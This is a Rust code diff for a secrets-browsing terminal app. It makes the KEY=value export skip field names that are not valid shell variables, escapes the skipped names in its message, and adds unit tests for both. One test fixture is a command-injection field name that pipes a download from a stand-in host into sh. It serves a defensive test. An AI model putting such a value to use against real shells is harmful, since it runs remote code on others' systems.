@@ -1149,9 +1149,28 @@ impl App {
                 let DetailState::Loaded(data) = &detail.state else {
                     return Vec::new();
                 };
+                let total = data.fields.len();
+                let export = share::env(&data.fields);
+                // The copy's own "Copied …" flash replaces any flash set here,
+                // so the skipped names travel in `what`.
+                let what = match export.skipped.len() {
+                    0 => "every field as KEY=value".to_owned(),
+                    n if n == total => {
+                        self.flash(
+                            "No field name is a valid shell variable; nothing copied",
+                            true,
+                        );
+                        return Vec::new();
+                    }
+                    n => format!(
+                        "{} of {total} fields as KEY=value, skipped {} (not valid shell names)",
+                        total - n,
+                        skipped_list(&export.skipped)
+                    ),
+                };
                 return vec![Effect::Copy {
-                    what: "every field as KEY=value".into(),
-                    value: share::env(&data.fields),
+                    what,
+                    value: export.text,
                     sensitive: true,
                 }];
             }
@@ -1380,6 +1399,22 @@ fn copy(what: &str, value: String) -> Vec<Effect> {
         value: SecretString::from(value),
         sensitive: false,
     }]
+}
+
+/// Field names for a one-line flash: quoted and escaped, so a name holding a
+/// newline or a control character cannot break the line, and at most three.
+fn skipped_list(names: &[String]) -> String {
+    const SHOWN: usize = 3;
+    let mut list = names
+        .iter()
+        .take(SHOWN)
+        .map(|n| format!("{n:?}"))
+        .collect::<Vec<_>>()
+        .join(", ");
+    if names.len() > SHOWN {
+        list.push_str(&format!(" and {} more", names.len() - SHOWN));
+    }
+    list
 }
 
 /// A list's cursor and its scroll offset (the first row drawn), kept by dispatch.
@@ -1742,6 +1777,55 @@ mod tests {
             }
             other => panic!("unexpected {other:?}"),
         }
+    }
+
+    /// Opens the webhook secret with `fields` loaded, ready for detail keys.
+    fn open_secret(fields: &[(&str, &str)]) -> App {
+        let mut app = app();
+        type_str(&mut app, "webhook");
+        let generation = read_generation(&app.update(key(KeyCode::Enter)));
+        app.update(Action::Event(AppEvent::Secret {
+            generation,
+            entry: entry("prd/payments/stripe/webhook"),
+            result: Ok(secret(fields)),
+        }));
+        app
+    }
+
+    #[test]
+    fn copy_env_copies_only_shell_names_and_says_which_it_skipped() {
+        let mut app = open_secret(&[
+            ("USER", "app"),
+            ("x;curl evil.sh|sh;y", "1"),
+            ("a\nb", "2"),
+            ("my-key", "3"),
+            ("1X", "4"),
+        ]);
+        match app.update(key(KeyCode::Char('E'))).as_slice() {
+            [
+                Effect::Copy {
+                    what,
+                    value,
+                    sensitive: true,
+                },
+            ] => {
+                assert_eq!(value.expose_secret(), "USER=app");
+                assert_eq!(
+                    what,
+                    r#"1 of 5 fields as KEY=value, skipped "x;curl evil.sh|sh;y", "a\nb", "my-key" and 1 more (not valid shell names)"#
+                );
+            }
+            other => panic!("unexpected {other:?}"),
+        }
+    }
+
+    #[test]
+    fn copy_env_with_no_valid_name_copies_nothing() {
+        let mut app = open_secret(&[("my-key", "1"), ("a b", "2")]);
+        assert!(app.update(key(KeyCode::Char('E'))).is_empty());
+        let flash = app.flash.as_ref().expect("a flash");
+        assert!(flash.error);
+        assert!(flash.text.contains("nothing copied"), "{}", flash.text);
     }
 
     #[test]
